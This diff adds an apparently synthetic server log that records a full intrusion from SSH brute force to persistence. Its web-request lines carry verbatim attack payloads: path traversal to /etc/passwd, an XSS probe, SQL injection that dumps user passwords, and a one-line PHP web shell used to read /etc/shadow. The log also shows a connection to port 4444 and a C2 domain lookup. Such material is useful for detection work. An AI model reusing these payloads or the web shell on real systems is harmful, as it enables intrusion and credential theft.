@@ -1,0 +1,39 @@
+Mar  5 02:14:01 webserver CRON[4521]: (root) CMD (/usr/lib/nagios/plugins/check_disk -w 20% -c 10%)
+Mar  5 02:14:03 webserver sshd[8841]: Accepted publickey for admin from 10.0.1.50 port 52100 ssh2
+Mar  5 02:15:22 webserver sshd[9102]: Failed password for root from 185.234.72.19 port 44312 ssh2
+Mar  5 02:15:24 webserver sshd[9102]: Failed password for root from 185.234.72.19 port 44312 ssh2
+Mar  5 02:15:25 webserver sshd[9102]: Failed password for root from 185.234.72.19 port 44312 ssh2
+Mar  5 02:15:27 webserver sshd[9102]: Failed password for root from 185.234.72.19 port 44312 ssh2
+Mar  5 02:15:28 webserver sshd[9102]: Failed password for root from 185.234.72.19 port 44312 ssh2
+Mar  5 02:15:30 webserver sshd[9103]: Failed password for invalid user admin from 185.234.72.19 port 44580 ssh2
+Mar  5 02:15:31 webserver sshd[9103]: Failed password for invalid user admin from 185.234.72.19 port 44580 ssh2
+Mar  5 02:15:33 webserver sshd[9104]: Failed password for invalid user test from 185.234.72.19 port 44821 ssh2
+Mar  5 02:15:45 webserver sshd[9105]: Accepted password for www-data from 185.234.72.19 port 45001 ssh2
+Mar  5 02:15:47 webserver sudo: www-data : TTY=pts/2 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash
+Mar  5 02:15:48 webserver su[9201]: pam_unix(su:session): session opened for user root by www-data(uid=33)
+Mar  5 02:16:01 webserver kernel: [45821.332] TCP: Possible SYN flooding on port 443. Sending cookies.
+Mar  5 02:16:15 webserver kernel: [45835.112] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=22
+Mar  5 02:16:22 webserver kernel: [45842.001] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=23
+Mar  5 02:16:23 webserver kernel: [45843.102] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=80
+Mar  5 02:16:24 webserver kernel: [45844.203] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=443
+Mar  5 02:16:25 webserver kernel: [45845.304] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=3306
+Mar  5 02:16:26 webserver kernel: [45846.405] Firewall: DROP IN=eth0 OUT= SRC=91.240.118.72 DST=10.0.1.20 PROTO=TCP DPT=8080
+185.234.72.19 - - [05/Mar/2026:02:17:01 +0000] "GET /admin/login.php HTTP/1.1" 200 4521
+185.234.72.19 - - [05/Mar/2026:02:17:05 +0000] "POST /admin/login.php HTTP/1.1" 302 0
+185.234.72.19 - - [05/Mar/2026:02:17:08 +0000] "GET /admin/../../../etc/passwd HTTP/1.1" 400 299
+185.234.72.19 - - [05/Mar/2026:02:17:10 +0000] "GET /search?q=<script>alert(document.cookie)</script> HTTP/1.1" 200 8192
+185.234.72.19 - - [05/Mar/2026:02:17:12 +0000] "GET /products?id=1'+OR+1=1--+ HTTP/1.1" 200 15823
+185.234.72.19 - - [05/Mar/2026:02:17:15 +0000] "GET /products?id=1+UNION+SELECT+username,password+FROM+users-- HTTP/1.1" 200 982
+185.234.72.19 - - [05/Mar/2026:02:17:18 +0000] "POST /upload.php HTTP/1.1" 200 48 "<?php system($_GET['cmd']); ?>"
+185.234.72.19 - - [05/Mar/2026:02:17:22 +0000] "GET /uploads/shell.php?cmd=id HTTP/1.1" 200 32
+185.234.72.19 - - [05/Mar/2026:02:17:25 +0000] "GET /uploads/shell.php?cmd=cat+/etc/shadow HTTP/1.1" 200 1520
+Mar  5 02:17:30 webserver kernel: [45910.882] audit: type=1400 msg=audit(1741140050.882:412): operation="exec" pid=9312 comm="bash" name="/dev/shm/.x" requested_mask="x"
+Mar  5 02:17:32 webserver crontab[9315]: (www-data) REPLACE (www-data) crontab entry modified
+Mar  5 02:17:35 webserver kernel: [45915.201] process 9320 (kworker/u:0) attempted to connect to 45.76.33.120:4444
+Mar  5 02:17:38 webserver sshd[9325]: reverse mapping checking getaddrinfo for 19-72-234-185.dynamic.example.com [185.234.72.19] failed
+Mar  5 02:17:40 webserver named[1201]: client 185.234.72.19#53491: query (cache) 'evil.c2server.xyz/A/IN' denied
+Mar  5 02:17:45 webserver kernel: [45925.551] Out of memory: Kill process 3122 (mysqld) score 901 or sacrifice child
+Mar  5 02:17:50 webserver postfix/smtpd[9401]: NOQUEUE: reject: RCPT from unknown[185.234.72.19]: 554 Relay access denied
+Mar  5 02:18:01 webserver systemd[1]: Starting Daily apt upgrade and clean activities...
+Mar  5 02:18:15 webserver systemd[1]: Started Daily apt upgrade and clean activities.
+Mar  5 02:18:30 webserver sshd[9501]: Received disconnect from 10.0.1.50 port 52100:11: disconnected by user
